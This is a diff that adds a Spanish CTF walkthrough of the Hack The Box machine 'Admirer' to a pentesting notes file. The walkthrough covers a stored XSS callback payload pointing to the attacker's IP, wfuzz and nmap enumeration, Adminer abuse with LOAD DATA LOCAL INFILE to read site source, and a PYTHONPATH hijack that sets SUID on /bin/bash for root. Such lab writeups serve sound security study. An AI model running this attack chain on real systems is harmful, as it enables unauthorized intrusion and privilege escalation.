@@ -45,6 +45,7 @@ máquinas y pasa las notas en crudo; el agente las enriquece y documenta.
    - 6.3 [XSS → os.system RCE → SUID bash](#63-xss--osystem-rce--suid-bash)
    - 6.4 [Sea (HTB) — dashboard root RCE](#64-sea-htb--dashboard-root-rce)
    - 6.5 [FTP anónimo (HTB) — flag desde archivo](#65-ftp-anónimo-htb--flag-desde-archivo)
+   - 6.6 [Admirer (HTB) — Adminer + PYTHONPATH hijack → SUID bash](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
 7. [Windows / Active Directory](#7-windows--active-directory)
    - 7.1 [Enumeración SMB](#71-enumeración-smb-escaneo-de-máquinas-windows)
    - 7.2 [Group Policy Preferences](#72-group-policy-preferences-groupxml--gpp-decrypt)
@@ -1063,6 +1064,116 @@ como root y ejecuta comandos del sistema**. Encadenando fuzzing → inyección d
 4. **Obtención de la bandera:** la flag se obtiene a partir de ese archivo.
 
 > Nota: el archivo con "gente" es el pivote del reto; revisarlo entrega la flag.
+
+## 6.6 Admirer (HTB) — Adminer + PYTHONPATH hijack → SUID bash
+
+Writeup mixto de técnicas eWPT / OSWE / OSCP: enumeración web, abuso de
+**Adminer** para volcar el código fuente del sitio con `LOAD DATA LOCAL INFILE`,
+y escalada de privilegios por **secuestro de `PYTHONPATH`** hasta una bash SUID.
+
+> ⚠️ Solo en máquinas de laboratorio/CTF autorizadas.
+
+### 6.6.1 Web: callback HTTP, enumeración y fuzzing
+
+Montar un servidor HTTP para recibir el callback (por ejemplo, desde un XSS
+almacenado que carga contenido remoto):
+
+```bash
+python3 -m http.server 80
+```
+
+Payload para que la víctima llame a tu IP (inyección de `<script>`):
+
+```html
+<script src=<tu-ip>></script>
+```
+
+Enumeración de rutas/tech web con scripts NSE de nmap:
+
+```bash
+nmap --script http-enum -p80 <ip> -oN webScan
+```
+
+Fuzzing de rutas con **wfuzz** (oculta los 404 con `--hc 404`):
+
+```bash
+wfuzz -c --hc=404 -t 200 -w <wordlist SecLists> <url>/FUZZ
+```
+
+Fuzzing filtrando por extensión (payload doble `FUZZ.FUZ2Z` + lista de extensiones):
+
+```bash
+wfuzz -c --hc=404 -t 200 -w <wordlist SecLists> -z list,php-html-txt <url>/FUZZ.FUZ2Z
+```
+
+Por fuerza bruta se descubre un panel con nombre similar a **adminer**.
+
+### 6.6.2 Adminer → LOAD DATA LOCAL INFILE (volcado de index.php)
+
+Una vez dentro de Adminer, se crea una base de datos y un usuario con todos los
+privilegios (desde la consola SQL de Adminer o el servidor MySQL):
+
+```sql
+USE Pwned;
+CREATE USER 'pwned'@'<ip-victima>' IDENTIFIED BY '<password>';
+GRANT ALL ON Pwned.* TO 'pwned'@'<ip-victima>';
+```
+
+Para exfiltrar el código fuente del sitio (`/var/www/html/index.php`) se usa la
+carga local de archivos de MySQL:
+
+```sql
+LOAD DATA LOCAL INFILE '/var/www/html/index.php'
+INTO TABLE <database>.<table>;
+```
+
+Esto vuelca el contenido de `index.php` en la tabla `<database>.<table>`; luego
+se hace `SELECT` para leer el código (equivalente a leer el archivo a través de
+la base de datos).
+
+### 6.6.3 Escalada: PYTHONPATH hijack → SUID bash
+
+Revisar qué puede ejecutar con sudo:
+
+```bash
+sudo -l
+```
+
+Inspeccionar las rutas de importación de Python (py2 y py3):
+
+```bash
+python -c 'import sys; print sys.path'        # py2
+python3 -c "import sys; print(sys.path)"      # py3
+```
+
+La máquina permite setear variables de entorno, así que se apunta `PYTHONPATH` a
+`/tmp` (queda PRIMERO en `sys.path`):
+
+```bash
+export PYTHONPATH=/tmp
+python3 -c "import sys; print(sys.path)"      # confirma que /tmp sale primero
+```
+
+Crear en `/tmp` un módulo `.py` que secuestra la importación (el script de admin
+hace `import <modulo>` y cargará el nuestro primero):
+
+```python
+import os
+os.system('chmod u+s /bin/bash')
+```
+
+Ejecutar el script del sistema con sudo y `PYTHONPATH` apuntando a `/tmp`:
+
+```bash
+sudo PYTHONPATH=/tmp /opt/scripts/admin_tasks.sh
+```
+
+El `.py` malicioso en `/tmp` se importa antes que el legítimo → fija el bit SUID
+en `/bin/bash`. Luego:
+
+```bash
+bash -p      # shell con SUID -> root
+```
 
 # 7. Windows / Active Directory
 
